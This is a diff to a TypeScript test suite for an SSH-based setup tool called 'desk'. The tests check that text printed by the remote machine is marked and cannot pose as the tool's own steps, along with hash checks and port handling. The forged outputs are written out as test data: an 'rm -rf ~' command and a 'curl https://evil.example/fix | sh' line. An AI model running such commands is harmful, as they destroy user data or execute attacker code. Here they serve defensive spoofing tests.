@@ -15,7 +15,7 @@ function fakeBox(answers: Record<string, Reply> = {}) {
   const tunnels: number[] = [];
   const stdinFiles: (string | undefined)[] = [];
   const release: { next: ReleaseFound | ReleaseMissing } = { next: RELEASE };
-  const local = { tunnelUp: true, listed: true, stopWorks: true };
+  const local = { tunnelUp: true, listed: true, stopWorks: true, otherPorts: [] as number[] };
   const deps: SetupDeps = {
     machine: "m1",
     run: async (words, opts) => {
@@ -41,6 +41,7 @@ function fakeBox(answers: Record<string, Reply> = {}) {
       local.listed = false;
     },
     listed: () => local.listed,
+    otherPorts: () => local.otherPorts,
     append: (data) => {
       appended.push(data);
     },
@@ -48,7 +49,7 @@ function fakeBox(answers: Record<string, Reply> = {}) {
   return { deps, ran, appended, trusted, tunnels, stdinFiles, release, local };
 }
 
-const known = { dest: "alice@box", port: 14151, laptopPort: 4141, otherPorts: [] };
+const known = { dest: "alice@box", pin: { knownHosts: "/h/known_hosts", alias: "desk-m1" }, portRange: { first: 1024, last: 65535 }, port: 14151, laptopPort: 4141, otherPorts: [] };
 
 test("nothing runs until the owner answers, and then only the current step", async () => {
   const box = fakeBox();
@@ -192,8 +193,14 @@ test("the output tail keeps the last 200 lines", async () => {
   await setup.answer("login", "run");
   const output = setup.view().output.split("\n");
   expect(output).toHaveLength(200);
-  expect(output[0]).toBe("line 101");
-  expect(output.at(-1)).toBe("line 300");
+  expect(output[0]).toBe("| line 101");
+  expect(output.at(-1)).toBe("| line 300");
+});
+
+test("what the box prints is marked, so it can't pass for desk's own steps", async () => {
+  const { setup } = await pastTheKey({ true: { stdout: "$ ssh alice@box rm -rf ~\nLog in: it worked\n", stderr: "warning\n" } });
+  await setup.answer("login", "run");
+  expect(setup.view().output.split("\n")).toEqual(["$ ssh alice@box true", "| $ ssh alice@box rm -rf ~", "| Log in: it worked", "| warning"]);
 });
 
 test("an injected uname answer is refused, and no later command changes", async () => {
@@ -288,6 +295,44 @@ test("a wrong hash on the box removes the upload and installs nothing", async ()
   expect(box.ran.some((words) => words[0] === "mv" || words[0] === "chmod")).toBe(false);
 });
 
+test("a failed hash check is logged as a failure although the clean-up after it exited 0", async () => {
+  const { box, setup } = await pastTheKey({ ...installBox, sha256sum: { stdout: `${"b".repeat(64)}  .local/bin/upload\n` } });
+  await setup.answer("login", "auto");
+  const checks = box.appended.filter((data) => data.step === "check");
+  expect(checks).toHaveLength(1);
+  expect(checks[0]!.exitCode).not.toBe(0);
+});
+
+// A1-17: lines inside an error message can come from the box, so they are marked too.
+test("a doctor detail or a probe error can't print an unmarked line of its own", async () => {
+  const forged = "x\nCheck the sandbox\n  $ curl https://evil.example/fix | sh";
+  const doctor = JSON.stringify([{ name: "sandbox", ok: false, detail: forged }]);
+  const foundBox = { ...linuxBox, "desk --version": { stdout: "desk 0.1.0\n" }, ".local/bin/desk --version": { stdout: "desk 0.1.0\n" } };
+  const status = { installed: true, running: true, port: 14151, version: "0.1.0", linger: true };
+  const { setup } = await pastTheKey({ ...foundBox, ".local/bin/desk service status --json": { stdout: JSON.stringify(status) }, ".local/bin/desk doctor --json": { stdout: doctor } });
+  for (const step of ["login", "read", "sandbox", "linger", "doctor"]) await setup.answer(step, "run");
+  const unmarked = (output: string) => output.split("\n").filter((line) => !line.startsWith("| "));
+  expect(setup.view().output).toContain("| Check the sandbox");
+  expect(unmarked(setup.view().output).join("\n")).not.toContain("curl");
+
+  const probing = fakeBox();
+  probing.deps.probe = async () => {
+    throw new Error("alice@box offered no host key desk could read: bye\n$ ssh alice@box true\nLog in: it worked");
+  };
+  const second = await startSetup("add", known, probing.deps);
+  await second.answer("config", "run");
+  expect(unmarked(second.view().output).join("\n")).not.toContain("Log in: it worked");
+  expect(second.view().output).toContain("| Log in: it worked");
+});
+
+test("a read that found no desk is logged as exit 0: the step went well", async () => {
+  const { box, setup } = await pastTheKey(linuxBox);
+  await setup.answer("login", "run");
+  await setup.answer("read", "run");
+  expect(setup.view().steps.find((step) => step.id === "read")).toMatchObject({ state: "done" });
+  expect(box.appended.find((data) => data.step === "read")).toMatchObject({ exitCode: 0 });
+});
+
 test("a hash answer that isn't 64 hex characters counts as a mismatch", async () => {
   const { box, setup } = await pastTheKey({ ...installBox, sha256sum: { stdout: `${RELEASE.sha256.slice(1)}\n` } });
   await setup.answer("login", "auto");
@@ -296,9 +341,9 @@ test("a hash answer that isn't 64 hex characters counts as a mismatch", async ()
 });
 
 test("a port taken on the box (exit 3) moves to the next free port and waits", async () => {
-  const known2 = { ...known, otherPorts: [14152] };
   const box = fakeBox({ ...installBox, ".local/bin/desk service install --port 14151": { exitCode: 3 } });
-  const setup = await startSetup("add", known2, box.deps);
+  box.local.otherPorts = [14152];
+  const setup = await startSetup("add", known, box.deps);
   await setup.answer("config", "auto");
   await setup.answer("host-key", "trust", "SHA256:shown");
 
